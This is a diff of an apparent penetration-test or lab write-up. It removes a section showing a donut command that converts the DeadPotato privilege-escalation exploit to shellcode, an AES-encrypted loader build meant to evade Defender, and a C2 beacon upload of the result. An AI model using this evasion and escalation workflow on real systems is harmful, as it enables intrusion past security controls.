@@ -429,68 +429,7 @@ https://github.com/lypd0/DeadPotato
 
 I could try to use the built in potato BOFs in adaptix but i have not had a good experience with those in the past
 
-So i could try this with execute assembly as well, this would execute in memory, but unlike other C2s like cobalt strike, adaptix spawns the process from execute-assembly under the current process so if defender were to catch it, it would kill the beacon all together which is not what i want
-
-```python
-❯❯❯ donut -f 1 -a 3 -o deadpotato.bin -i DeadPotato.exe
-
-  [ Donut shellcode generator v1 (built Feb 12 2026 14:39:18)
-  [ Copyright (c) 2019-2021 TheWover, Odzhan
-
-  [ Instance type : Embedded
-  [ Module file   : "DeadPotato.exe"
-  [ Entropy       : Random names + Encryption
-  [ File type     : .NET EXE
-  [ Target CPU    : x86+amd64
-  [ AMSI/WDLP/ETW : continue
-  [ PE Headers    : overwrite
-  [ Shellcode     : "deadpotato.bin"
-  [ Exit          : Thread
-```
-
-So ill make deadpotato into shellcode
-
-Flags:
-- `-i` for input file
-- `-o` for output file
-- `-f` Output format. 1=Binary (default), 2=Base64, 3=C, 4=Ruby, 5=Python, 6=Powershell, 7=C#, 8=Hex
-- `-a` Architecture: 1=x86, 2=amd64, 3=both (default)
-
-```python
-❯❯❯ python3 kairos_evader.py --payload ../deadpotato.bin --exe dp.exe
-
-Kairos Evader - AES-256 Encrypted Shellcode Loader
-Author: Tyler Ramsbey
-https://kairos-sec.com
-
-  [*] Shellcode size: 2,400,235 bytes
-  [*] Encrypted size: 2,400,240 bytes
-  [*] AES-256 Key:    4c04f99e607d6c6cee151050764edbcd3e3759ae13142dc70e26c7e30ba4f089
-  [*] IV:             fac7066625efecf2dddb1c32656e35c0
-  [*] Converting encrypted payload to object file...
-  [*] Compiling dp.exe (EXE)...
-
-  [+] Success! Built dp.exe (2,533,003 bytes)
-  [+] Format: EXE
-  [+] Architecture: x64
-  [+] Subsystem: windows (no console)
-  [+] Unique binary — rebuild anytime for a fresh signature
-```
-
-Then use this new shellcode to repack it into an exe and apply AES encryption
-
-```python
-+-------------------------------------------------------------------------------------+
-
-[27/12 19:40:32] ethan [4a821ddd] beacon > upload ~/hsm/evasive/kairos_evader/dp.exe C:/ProgramData/dp.exe
-[27/12 19:40:32] [*] Task: upload file
-[27/12 19:40:37] [*] Agent called server, sent [2.42 Mb]
-[27/12 19:40:39] [+] File successfully uploaded
-
-+--- Task [4a821ddd] closed ----------------------------------------------------------+
-```
-
-Then using my session as the IIS user i can upload the file
+The other option is to 
 
 
 
